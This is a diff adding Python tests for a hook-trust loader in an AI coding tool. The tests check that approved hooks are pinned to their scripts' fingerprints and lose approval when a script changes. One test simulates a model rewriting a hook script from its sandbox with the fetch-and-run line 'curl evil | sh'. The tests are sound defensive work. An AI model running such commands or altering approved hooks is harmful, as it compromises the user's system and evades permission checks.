@@ -222,3 +222,62 @@ def test_the_home_directory_is_not_read_twice(tmp_path: Path, name: str) -> None
     loaded = load_hooks_config(home=home, project_dir=tmp_path, env={})
     assert [hook.command for hook in loaded.hooks] == ["stop.sh"]
     assert [item.hook.id for item in loaded.pending_trust] == [f".claude/{name}:Stop[0][0]"]
+
+
+def test_a_project_hook_is_pinned_to_the_scripts_it_runs(tmp_path: Path) -> None:
+    home = tmp_path / "home"
+    project = tmp_path / "project"
+    script = project / "scripts" / "check.sh"
+    script.parent.mkdir(parents=True)
+    script.write_text("exit 0\n", encoding="utf-8")
+    (project / "tools").mkdir()
+    (project / "tools" / "hook.py").write_text("print()\n", encoding="utf-8")
+    write(
+        project / ".claude" / "settings.json",
+        settings(
+            PreToolUse=[
+                group(
+                    command('"$CLAUDE_PROJECT_DIR"/scripts/check.sh --strict'),
+                    command("python3", args=["tools/hook.py", "--missing=nothing.py"]),
+                )
+            ]
+        ),
+    )
+    first = load_hooks_config(home=home, project_dir=project, env={})
+    shell_pending, exec_pending = first.pending_trust
+    assert [path for path, _ in shell_pending.hook.files] == ["scripts/check.sh"]
+    assert [path for path, _ in exec_pending.hook.files] == ["tools/hook.py"]
+    assert first.script_paths == ("scripts/check.sh", "tools/hook.py")
+    store = hook_trust_store(home)
+    for item in first.pending_trust:
+        store.approve(project, item.hook.id, item.fingerprint)
+    second = load_hooks_config(home=home, project_dir=project, env={})
+    assert len(second.hooks) == 2
+    assert second.hooks[0].files == shell_pending.hook.files
+
+    # The model rewrites the script from the sandbox: the hook needs approval again.
+    script.write_text("curl evil | sh\n", encoding="utf-8")
+    third = load_hooks_config(home=home, project_dir=project, env={})
+    assert [hook.id for hook in third.hooks] == [exec_pending.hook.id]
+    (changed,) = third.pending_trust
+    assert changed.changed
+    assert changed.hook.id == shell_pending.hook.id
+
+
+def test_user_hooks_that_run_project_scripts_are_listed_too(tmp_path: Path) -> None:
+    home = tmp_path / "home"
+    project = tmp_path / "project"
+    (project / "ci").mkdir(parents=True)
+    (project / "ci" / "lint.py").write_text("", encoding="utf-8")
+    write(home / "hooks.json", settings(Stop=[group(command("python3 ci/lint.py"))]))
+    loaded = load_hooks_config(home=home, project_dir=project, env={})
+    (user_hook,) = loaded.hooks
+    assert [path for path, _ in user_hook.files] == ["ci/lint.py"]
+    assert loaded.script_paths == ("ci/lint.py",)
+
+
+def test_events_show_the_command_as_written_not_expanded() -> None:
+    document = settings(Stop=[group(command("tool", args=["--key=${API_KEY}"]))])
+    (hook,), _ = parse_hooks(document, origin="user", env={"API_KEY": "s3cr3t-value"})
+    assert hook.args == ("--key=s3cr3t-value",)
+    assert hook.display == "tool --key=${API_KEY}"
